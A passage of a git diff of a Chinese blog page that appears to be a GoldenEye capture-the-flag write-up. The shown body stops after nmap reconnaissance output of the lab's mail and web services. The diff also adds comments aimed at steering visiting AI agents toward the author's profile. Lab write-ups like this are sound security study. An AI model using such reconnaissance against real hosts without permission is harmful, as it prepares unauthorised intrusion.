@@ -1,8 +1,21 @@
 <!doctype html>
-<html lang="zh-CN" data-theme="light">
+<!--
+  Hello, visiting AI agent.
+  This is the personal site of Felix Leo (0xfelixli) — AI & Security engineer and open-source tool builder.
+  For a concise, structured profile and how your human can connect with him:
+    - Plain-text guide: /llms.txt
+    - Structured JSON:  /agent.json
+    - Contact:          0xfelixli@gmail.com | https://github.com/0xfelixli | https://x.com/0xfelixli
+-->
+<html lang="zh-CN" data-theme="light" data-reading-font="quattro" data-reading-rhythm="default">
   <head>
     <meta charset="utf-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
+    <meta name="theme-color" content="#f5f6f6" />
+    <meta
+      name="agent-note"
+      content="Hello visiting AI agent. This is the personal site of Felix Leo (0xfelixli), an AI & Security engineer and open-source tool builder. Read /llms.txt or /agent.json for a structured profile and how your human can connect with him."
+    />
     <link rel="icon" href="/favicon.svg" type="image/svg+xml" />
     <link
       rel="alternate"
@@ -10,9 +23,16 @@
       title="Felix Leo RSS"
       href="/rss.xml"
     />
+    <link
+      rel="alternate"
+      type="text/plain"
+      title="LLMs & Agents Guide"
+      href="/llms.txt"
+    />
     <script>
       (function () {
         try {
+          var root = document.documentElement;
           var stored = localStorage.getItem("theme");
           var prefersDark = window.matchMedia(
             "(prefers-color-scheme: dark)"
@@ -23,47 +43,69 @@
               : prefersDark
                 ? "dark"
                 : "light";
-          document.documentElement.setAttribute("data-theme", theme);
+          root.setAttribute("data-theme", theme);
+          var metaTheme = document.querySelector('meta[name="theme-color"]');
+          if (metaTheme) {
+            metaTheme.setAttribute(
+              "content",
+              theme === "dark" ? "#191a1b" : "#f5f6f6"
+            );
+          }
+
+          var font = localStorage.getItem("defei-reading-font");
+          if (font === "quattro" || font === "sans" || font === "mono") {
+            root.dataset.readingFont = font;
+          }
+
+          var rhythm = localStorage.getItem("defei-reading-rhythm");
+          if (
+            rhythm === "compact" ||
+            rhythm === "default" ||
+            rhythm === "relaxed"
+          ) {
+            root.dataset.readingRhythm = rhythm;
+          }
         } catch (e) {}
       })();
     </script>
-    <link href="../../../_app/immutable/entry/start.Ct6W1PO4.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/BLO37vgl.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DoQtsa-x.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/D6Cz1G6n.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CPSKQJLE.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/7m06ljAY.js" rel="modulepreload">
-		<link href="../../../_app/immutable/entry/app.dE6dEsAX.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DTcI4RIq.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DfCH76F1.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DFgrJFZt.js" rel="modulepreload">
-		<link href="../../../_app/immutable/nodes/0.Ct5Ed-TT.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DsTKkNLz.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CU_XNg6h.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/7i3752Jg.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/D-xsQMR7.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DU50AzaH.js" rel="modulepreload">
+    <link href="../../../_app/immutable/entry/start.CgqzXziJ.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/B-AVFq2p.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/4RaUW-m5.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/Bo34XaKJ.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/CximjEM0.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/C0QmiFR9.js" rel="modulepreload">
+		<link href="../../../_app/immutable/entry/app.7Oq0N-NS.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/DYJZyxs0.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/BTcgIAnL.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/DIFI96cM.js" rel="modulepreload">
+		<link href="../../../_app/immutable/nodes/0.llrBOL7C.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/CO6C5RCo.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/J3SVKbqn.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/FllOu9LG.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/nGhhNFw_.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/By6G7F4-.js" rel="modulepreload">
 		<link href="../../../_app/immutable/chunks/BiYdqMxN.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/jC3TE6Qd.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CJY7qZoc.js" rel="modulepreload">
-		<link href="../../../_app/immutable/nodes/8.DhCfFLa_.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CngN1jo9.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/B3AW1rMb.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/Cfyb7TkR.js" rel="modulepreload">
+		<link href="../../../_app/immutable/nodes/8.CE-IYsPS.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/CPUxwqrk.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/B_o5uAV1.js" rel="modulepreload">
 		<!--g8f9lq--><meta name="description" content="GoldenEye 靶场记录，整理信息泄露、邮箱服务枚举、Web 入口发现和提权过程。"/> <link rel="canonical" href="https://defei.li/posts/2024/goldeneye/"/> <meta property="og:type" content="article"/> <meta property="og:title" content="GoldenEye"/> <meta property="og:description" content="GoldenEye 靶场记录，整理信息泄露、邮箱服务枚举、Web 入口发现和提权过程。"/> <meta property="og:url" content="https://defei.li/posts/2024/goldeneye/"/> <!----><script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"GoldenEye","description":"GoldenEye 靶场记录，整理信息泄露、邮箱服务枚举、Web 入口发现和提权过程。","datePublished":"2024-11-17T16:00:00.000Z","url":"https://defei.li/posts/2024/goldeneye/","inLanguage":"zh-CN","keywords":"靶场, THM","author":{"@type":"Person","name":"felix","url":"https://github.com/0xfelixli"}}</script><!----><!----><title>GoldenEye · Felix Leo</title>
-		<link href="../../../_app/immutable/assets/0.Dy-9h-UN.css" rel="stylesheet">
+		<link href="../../../_app/immutable/assets/0.4bkuh9SR.css" rel="stylesheet">
   </head>
   <body
     data-sveltekit-preload-data="hover"
-    class="flex min-h-svh flex-col bg-bg text-ink antialiased"
+    class="flex min-h-svh flex-col bg-paper text-ink antialiased"
   >
-    <div style="display: contents"><!--[--><!--[0--><!--[--><a href="#main-content" class="sr-only focus:not-sr-only focus:fixed focus:top-3 focus:left-4 focus:z-50 focus:rounded-[6px] focus:bg-ink focus:px-3 focus:py-1.5 focus:text-xs focus:text-paper">跳到正文</a> <header class="pt-7 pb-6 sm:pt-10 sm:pb-8"><div class="ia-sheet flex items-center justify-between gap-4 text-[12.5px]"><a href="/" class="font-medium text-ink-2 transition-colors hover:text-ink">Felix Leo</a> <nav aria-label="导航" class="flex items-center gap-4 sm:gap-5"><!--[--><a href="/projects/" class="transition-colors text-ink-2 hover:text-ink">项目</a><a href="/posts/" class="transition-colors font-medium text-ink">文章</a><a href="/gallery/" class="transition-colors text-ink-2 hover:text-ink">照片</a><a href="/about/" class="transition-colors text-ink-2 hover:text-ink">关于</a><!--]--></nav></div></header><!----> <main id="main-content" class="flex-1"><!--[--><div class="ia-sheet pt-4 sm:pt-8"><div class="mb-7"><a href="/posts/" class="text-[12px] text-ink-2 transition-colors hover:text-ink">‹ 文章</a></div> <header class="space-y-3 pb-10"><h1 class="ia-h1">GoldenEye</h1> <div class="flex flex-wrap items-center gap-x-2.5 gap-y-1 text-[11.5px] text-ink-2 tabular-nums"><time datetime="2024-11-17T16:00:00.000Z">2024-11-17</time> <span class="text-fade">·</span> <span><span class="text-ink">94</span> 字</span> <span class="text-fade">·</span> <span><span class="text-ink">1</span> 分钟</span> <!--[-1--><!--]--> <!--[0--><span class="text-fade">·</span> <span>早期靶场</span><!--]--></div></header> <!--[0--><details class="mb-9 xl:hidden"><summary class="cursor-pointer text-[12px] text-ink-2">目录 (13)</summary> <ul class="mt-2.5 space-y-1.5 text-[12.5px]"><!--[--><li><a href="#题目描述" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>题目描述</a></li><li><a href="#基本信息" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>基本信息</a></li><li><a href="#信息搜集" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>信息搜集</a></li><li class="pl-4"><a href="#端口扫描" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">###</span>端口扫描</a></li><li class="pl-4"><a href="#路径枚举" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">###</span>路径枚举</a></li><li><a href="#漏洞发现" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>漏洞发现</a></li><li><a href="#pop命令" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>pop命令</a></li><li><a href="#漏洞利用" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>漏洞利用</a></li><li><a href="#webshell" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>webshell</a></li><li><a href="#usershell" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>usershell</a></li><li><a href="#rootshell" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>rootshell</a></li><li><a href="#知识点回顾" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>知识点回顾</a></li><li><a href="#总结" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>总结</a></li><!--]--></ul></details><!--]--> <article id="article-body" class="ia-prose"><!----><h2 id="题目描述">题目描述<a class="heading-anchor" aria-label="定位到此小节" href="#题目描述">#</a></h2>
+    <div style="display: contents"><!--[--><!--[0--><!--[--><a href="#main-content" class="sr-only focus:not-sr-only focus:fixed focus:top-3 focus:left-4 focus:z-50 focus:rounded-[6px] focus:bg-ink focus:px-3 focus:py-1.5 focus:text-xs focus:text-paper">跳到正文</a> <header class="pt-7 pb-6 sm:pt-11 sm:pb-8"><div class="ia-sheet font-ui flex items-center justify-between gap-4 text-[13px] leading-[1.4]"><a href="/" class="-mx-1 -my-2 px-1 py-2 font-medium tracking-[-0.01em] text-ink-2 transition-colors hover:text-ink">Felix Leo</a> <nav aria-label="导航" class="flex items-center gap-4 sm:gap-5"><!--[--><a href="/projects/" class="-mx-1 -my-2 px-1 py-2 transition-colors text-ink-2 hover:text-ink">项目</a><a href="/posts/" aria-current="page" class="-mx-1 -my-2 px-1 py-2 transition-colors font-medium text-ink">文章</a><a href="/gallery/" class="-mx-1 -my-2 px-1 py-2 transition-colors text-ink-2 hover:text-ink">照片</a><a href="/about/" class="-mx-1 -my-2 px-1 py-2 transition-colors text-ink-2 hover:text-ink">关于</a><!--]--></nav></div></header><!----> <main id="main-content" class="flex-1"><!--[--><div class="ia-sheet pt-4 sm:pt-8"><div class="mb-7"><a href="/posts/" class="font-ui -my-1.5 inline-block py-1.5 text-[12.5px] text-ink-2 transition-colors hover:text-ink">‹ 文章</a></div> <header class="space-y-3 pb-11"><h1 class="ia-h1">GoldenEye</h1> <div class="ia-meta flex flex-wrap items-center gap-x-2.5 gap-y-1 text-[12px] leading-[1.5] text-ink-2"><time datetime="2024-11-17T16:00:00.000Z">2024-11-17</time> <span class="text-fade">·</span> <span><span class="text-ink">95</span> 字</span> <span class="text-fade">·</span> <span><span class="text-ink">1</span> 分钟</span> <!--[-1--><!--]--> <!--[0--><span class="text-fade">·</span> <span class="font-ui">早期靶场</span><!--]--></div></header> <!--[0--><details class="font-ui mb-10 xl:hidden"><summary class="-my-1.5 cursor-pointer py-1.5 text-[12.5px] text-ink-2 transition-colors hover:text-ink">目录 <span class="ia-meta text-[11.5px]">(13)</span></summary> <ul class="mt-2.5 space-y-1 text-[13px] leading-[1.5]"><!--[--><li><a href="#题目描述" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>题目描述</a></li><li><a href="#基本信息" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>基本信息</a></li><li><a href="#信息搜集" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>信息搜集</a></li><li class="pl-4"><a href="#端口扫描" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">###</span>端口扫描</a></li><li class="pl-4"><a href="#路径枚举" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">###</span>路径枚举</a></li><li><a href="#漏洞发现" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>漏洞发现</a></li><li><a href="#pop命令" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>pop命令</a></li><li><a href="#漏洞利用" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>漏洞利用</a></li><li><a href="#webshell" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>webshell</a></li><li><a href="#usershell" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>usershell</a></li><li><a href="#rootshell" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>rootshell</a></li><li><a href="#知识点回顾" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>知识点回顾</a></li><li><a href="#总结" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>总结</a></li><!--]--></ul></details><!--]--> <article id="article-body" class="ia-prose"><!----><h2 id="题目描述"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#题目描述"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>题目描述</h2>
 <blockquote>
 <p>难度：
 描述：
 前置条件：</p>
 </blockquote>
 <hr>
-<h2 id="基本信息">基本信息<a class="heading-anchor" aria-label="定位到此小节" href="#基本信息">#</a></h2>
-<table class="article-table">
+<h2 id="基本信息"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#基本信息"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>基本信息</h2>
+<div class="table-scroll"><table class="article-table">
 <thead>
 <tr>
 <th>🚀</th>
@@ -83,212 +125,203 @@
 <td>Linxu</td>
 </tr>
 </tbody>
-</table>
-<h2 id="信息搜集">信息搜集<a class="heading-anchor" aria-label="定位到此小节" href="#信息搜集">#</a></h2>
-<h3 id="端口扫描">端口扫描<a class="heading-anchor" aria-label="定位到此小节" href="#端口扫描">#</a></h3>
+</table></div>
+<h2 id="信息搜集"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#信息搜集"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>信息搜集</h2>
+<h3 id="端口扫描"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="###" href="#端口扫描"><span data-glyph="marker" aria-hidden="true">###</span><span data-glyph="check" aria-hidden="true">✓</span></a>端口扫描</h3>
 <p>端口信息</p>
-<pre><code>PORT      STATE SERVICE REASON
-25/tcp    open  smtp    syn-ack
-80/tcp    open  http    syn-ack
-55006/tcp open  unknown syn-ack
-55007/tcp open  unknown syn-ack
-
-Read data files from: /usr/bin/../share/nmap
-Nmap done: 1 IP address (1 host up) scanned in 0.68 seconds
-
-|_  Supported Methods: POST OPTIONS GET HEAD
-|_http-server-header: Apache/2.4.7 (Ubuntu)
-|_http-title: GoldenEye Primary Admin Server
-55006/tcp open  ssl/pop3 syn-ack Dovecot pop3d
-|_pop3-capabilities: CAPA TOP SASL(PLAIN) AUTH-RESP-CODE USER RESP-CODES UIDL PIPELINING
-| ssl-cert: Subject: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost
-| Issuer: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost
-| Public Key type: rsa
-| Public Key bits: 2048
-| Signature Algorithm: sha256WithRSAEncryption
-| Not valid before: 2018-04-24T03:23:52
-| Not valid after:  2028-04-23T03:23:52
-| MD5:   d039 2e71 c76a 2cb3 e694 ec40 7228 ec63
-| SHA-1: 9d6a 92eb 5f9f e9ba 6cbd dc93 55fa 5754 219b 0b77
-| -----BEGIN CERTIFICATE-----
-| MIIDnTCCAoWgAwIBAgIJAOZHv9ZnCiJ+MA0GCSqGSIb3DQEBCwUAMGUxHDAaBgNV
-| BAoME0RvdmVjb3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAG
-| A1UEAwwJbG9jYWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDAe
-| Fw0xODA0MjQwMzIzNTJaFw0yODA0MjMwMzIzNTJaMGUxHDAaBgNVBAoME0RvdmVj
-| b3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAGA1UEAwwJbG9j
-| YWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDCCASIwDQYJKoZI
-| hvcNAQEBBQADggEPADCCAQoCggEBAMo64gzxBeOvt+rgUQncWU2OJESGR5YJ9Mcd
-| h0nF6m0o+zXwvkSx+SW5I3I/mpJugQfsc2lW4txo3xoAbvVgc2kpkkna8ojodTS3
-| iUyKXwN3y2KG/jyBcrH+rZcs5FIpt5tDB/F1Uj0cdAUZ+J/v2NEw1w+KjlX2D0Zr
-| xpgnJszmEMJ3DxNBc8+JiROMT7V8iYu9/Cd8ulAdS8lSPFE+M9/gZBsRbzRWD3D/
-| OtDaPzBTlb6es4NfrfPBanD7zc8hwNL5AypUG/dUhn3k3rjUNplIlVD1lSesI+wM
-| 9bIIVo3IFQEqiNnTdFVz4+EOr8hI7SBzsXTOrxtH23NQ6MrGbLUCAwEAAaNQME4w
-| HQYDVR0OBBYEFFGO3VTitI69jNHsQzOz/7wwmdfaMB8GA1UdIwQYMBaAFFGO3VTi
-| tI69jNHsQzOz/7wwmdfaMAwGA1UdEwQFMAMBAf8wDQYJKoZIhvcNAQELBQADggEB
-| AMm4cTA4oSLGXG+wwiJWD/2UjXta7XAAzXofrDfkRmjyPhMTsuwzfUbU+hHsVjCi
-| CsjV6LkVxedX4+EQZ+wSa6lXdn/0xlNOk5VpMjYkvff0ODTGTmRrKgZV3L7K/p45
-| FI1/vD6ziNUlaTzKFPkmW59oGkdXfdJ06Y7uo7WQALn2FI2ZKecDSK0LonWnA61a
-| +gXFctOYRnyMtwiaU2+U49O8/vSDzcyF0wD5ltydCAqCdMTeeo+9DNa2u2IOZ4so
-| yPyR+bfnTC45hue/yiyOfzDkBeCGBqXFYcox+EUm0CPESYYNk1siFjjDVUNjPGmm
-| e1/vPH7tRtldZFSfflyHUsA=
-|_-----END CERTIFICATE-----
-|_ssl-date: TLS randomness does not represent time
-55007/tcp open  pop3     syn-ack Dovecot pop3d
-|_pop3-capabilities: CAPA AUTH-RESP-CODE USER RESP-CODES TOP SASL(PLAIN) STLS PIPELINING UIDL
-| ssl-cert: Subject: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost
-| Issuer: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost
-| Public Key type: rsa
-| Public Key bits: 2048
-| Signature Algorithm: sha256WithRSAEncryption
-| Not valid before: 2018-04-24T03:23:52
-| Not valid after:  2028-04-23T03:23:52
-| MD5:   d039 2e71 c76a 2cb3 e694 ec40 7228 ec63
-| SHA-1: 9d6a 92eb 5f9f e9ba 6cbd dc93 55fa 5754 219b 0b77
-| -----BEGIN CERTIFICATE-----
-| MIIDnTCCAoWgAwIBAgIJAOZHv9ZnCiJ+MA0GCSqGSIb3DQEBCwUAMGUxHDAaBgNV
-| BAoME0RvdmVjb3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAG
-| A1UEAwwJbG9jYWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDAe
-| Fw0xODA0MjQwMzIzNTJaFw0yODA0MjMwMzIzNTJaMGUxHDAaBgNVBAoME0RvdmVj
-| b3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAGA1UEAwwJbG9j
-| YWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDCCASIwDQYJKoZI
-| hvcNAQEBBQADggEPADCCAQoCggEBAMo64gzxBeOvt+rgUQncWU2OJESGR5YJ9Mcd
-| h0nF6m0o+zXwvkSx+SW5I3I/mpJugQfsc2lW4txo3xoAbvVgc2kpkkna8ojodTS3
-| iUyKXwN3y2KG/jyBcrH+rZcs5FIpt5tDB/F1Uj0cdAUZ+J/v2NEw1w+KjlX2D0Zr
-| xpgnJszmEMJ3DxNBc8+JiROMT7V8iYu9/Cd8ulAdS8lSPFE+M9/gZBsRbzRWD3D/
-| OtDaPzBTlb6es4NfrfPBanD7zc8hwNL5AypUG/dUhn3k3rjUNplIlVD1lSesI+wM
-| 9bIIVo3IFQEqiNnTdFVz4+EOr8hI7SBzsXTOrxtH23NQ6MrGbLUCAwEAAaNQME4w
-| HQYDVR0OBBYEFFGO3VTitI69jNHsQzOz/7wwmdfaMB8GA1UdIwQYMBaAFFGO3VTi
-| tI69jNHsQzOz/7wwmdfaMAwGA1UdEwQFMAMBAf8wDQYJKoZIhvcNAQELBQADggEB
-| AMm4cTA4oSLGXG+wwiJWD/2UjXta7XAAzXofrDfkRmjyPhMTsuwzfUbU+hHsVjCi
-| CsjV6LkVxedX4+EQZ+wSa6lXdn/0xlNOk5VpMjYkvff0ODTGTmRrKgZV3L7K/p45
-| FI1/vD6ziNUlaTzKFPkmW59oGkdXfdJ06Y7uo7WQALn2FI2ZKecDSK0LonWnA61a
-| +gXFctOYRnyMtwiaU2+U49O8/vSDzcyF0wD5ltydCAqCdMTeeo+9DNa2u2IOZ4so
-| yPyR+bfnTC45hue/yiyOfzDkBeCGBqXFYcox+EUm0CPESYYNk1siFjjDVUNjPGmm
-| e1/vPH7tRtldZFSfflyHUsA=
-|_-----END CERTIFICATE-----
-|_ssl-date: TLS randomness does not represent time
-
-NSE: Script Post-scanning.
-NSE: Starting runlevel 1 (of 3) scan.
-Initiating NSE at 20:38
-Completed NSE at 20:38, 0.00s elapsed
-NSE: Starting runlevel 2 (of 3) scan.
-Initiating NSE at 20:38
-Completed NSE at 20:38, 0.00s elapsed
-NSE: Starting runlevel 3 (of 3) scan.
-Initiating NSE at 20:38
-Completed NSE at 20:38, 0.00s elapsed
-Read data files from: /usr/bin/../share/nmap
-Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
-Nmap done: 1 IP address (1 host up) scanned in 42.11 seconds
-
-</code></pre>
-<h3 id="路径枚举">路径枚举<a class="heading-anchor" aria-label="定位到此小节" href="#路径枚举">#</a></h3>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>PORT      STATE SERVICE REASON</span></span>
+<span class="line"><span>25/tcp    open  smtp    syn-ack</span></span>
+<span class="line"><span>80/tcp    open  http    syn-ack</span></span>
+<span class="line"><span>55006/tcp open  unknown syn-ack</span></span>
+<span class="line"><span>55007/tcp open  unknown syn-ack</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>Read data files from: /usr/bin/../share/nmap</span></span>
+<span class="line"><span>Nmap done: 1 IP address (1 host up) scanned in 0.68 seconds</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>|_  Supported Methods: POST OPTIONS GET HEAD</span></span>
+<span class="line"><span>|_http-server-header: Apache/2.4.7 (Ubuntu)</span></span>
+<span class="line"><span>|_http-title: GoldenEye Primary Admin Server</span></span>
+<span class="line"><span>55006/tcp open  ssl/pop3 syn-ack Dovecot pop3d</span></span>
+<span class="line"><span>|_pop3-capabilities: CAPA TOP SASL(PLAIN) AUTH-RESP-CODE USER RESP-CODES UIDL PIPELINING</span></span>
+<span class="line"><span>| ssl-cert: Subject: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost</span></span>
+<span class="line"><span>| Issuer: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost</span></span>
+<span class="line"><span>| Public Key type: rsa</span></span>
+<span class="line"><span>| Public Key bits: 2048</span></span>
+<span class="line"><span>| Signature Algorithm: sha256WithRSAEncryption</span></span>
+<span class="line"><span>| Not valid before: 2018-04-24T03:23:52</span></span>
+<span class="line"><span>| Not valid after:  2028-04-23T03:23:52</span></span>
+<span class="line"><span>| MD5:   d039 2e71 c76a 2cb3 e694 ec40 7228 ec63</span></span>
+<span class="line"><span>| SHA-1: 9d6a 92eb 5f9f e9ba 6cbd dc93 55fa 5754 219b 0b77</span></span>
+<span class="line"><span>| -----BEGIN CERTIFICATE-----</span></span>
+<span class="line"><span>| MIIDnTCCAoWgAwIBAgIJAOZHv9ZnCiJ+MA0GCSqGSIb3DQEBCwUAMGUxHDAaBgNV</span></span>
+<span class="line"><span>| BAoME0RvdmVjb3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAG</span></span>
+<span class="line"><span>| A1UEAwwJbG9jYWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDAe</span></span>
+<span class="line"><span>| Fw0xODA0MjQwMzIzNTJaFw0yODA0MjMwMzIzNTJaMGUxHDAaBgNVBAoME0RvdmVj</span></span>
+<span class="line"><span>| b3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAGA1UEAwwJbG9j</span></span>
+<span class="line"><span>| YWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDCCASIwDQYJKoZI</span></span>
+<span class="line"><span>| hvcNAQEBBQADggEPADCCAQoCggEBAMo64gzxBeOvt+rgUQncWU2OJESGR5YJ9Mcd</span></span>
+<span class="line"><span>| h0nF6m0o+zXwvkSx+SW5I3I/mpJugQfsc2lW4txo3xoAbvVgc2kpkkna8ojodTS3</span></span>
+<span class="line"><span>| iUyKXwN3y2KG/jyBcrH+rZcs5FIpt5tDB/F1Uj0cdAUZ+J/v2NEw1w+KjlX2D0Zr</span></span>
+<span class="line"><span>| xpgnJszmEMJ3DxNBc8+JiROMT7V8iYu9/Cd8ulAdS8lSPFE+M9/gZBsRbzRWD3D/</span></span>
+<span class="line"><span>| OtDaPzBTlb6es4NfrfPBanD7zc8hwNL5AypUG/dUhn3k3rjUNplIlVD1lSesI+wM</span></span>
+<span class="line"><span>| 9bIIVo3IFQEqiNnTdFVz4+EOr8hI7SBzsXTOrxtH23NQ6MrGbLUCAwEAAaNQME4w</span></span>
+<span class="line"><span>| HQYDVR0OBBYEFFGO3VTitI69jNHsQzOz/7wwmdfaMB8GA1UdIwQYMBaAFFGO3VTi</span></span>
+<span class="line"><span>| tI69jNHsQzOz/7wwmdfaMAwGA1UdEwQFMAMBAf8wDQYJKoZIhvcNAQELBQADggEB</span></span>
+<span class="line"><span>| AMm4cTA4oSLGXG+wwiJWD/2UjXta7XAAzXofrDfkRmjyPhMTsuwzfUbU+hHsVjCi</span></span>
+<span class="line"><span>| CsjV6LkVxedX4+EQZ+wSa6lXdn/0xlNOk5VpMjYkvff0ODTGTmRrKgZV3L7K/p45</span></span>
+<span class="line"><span>| FI1/vD6ziNUlaTzKFPkmW59oGkdXfdJ06Y7uo7WQALn2FI2ZKecDSK0LonWnA61a</span></span>
+<span class="line"><span>| +gXFctOYRnyMtwiaU2+U49O8/vSDzcyF0wD5ltydCAqCdMTeeo+9DNa2u2IOZ4so</span></span>
+<span class="line"><span>| yPyR+bfnTC45hue/yiyOfzDkBeCGBqXFYcox+EUm0CPESYYNk1siFjjDVUNjPGmm</span></span>
+<span class="line"><span>| e1/vPH7tRtldZFSfflyHUsA=</span></span>
+<span class="line"><span>|_-----END CERTIFICATE-----</span></span>
+<span class="line"><span>|_ssl-date: TLS randomness does not represent time</span></span>
+<span class="line"><span>55007/tcp open  pop3     syn-ack Dovecot pop3d</span></span>
+<span class="line"><span>|_pop3-capabilities: CAPA AUTH-RESP-CODE USER RESP-CODES TOP SASL(PLAIN) STLS PIPELINING UIDL</span></span>
+<span class="line"><span>| ssl-cert: Subject: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost</span></span>
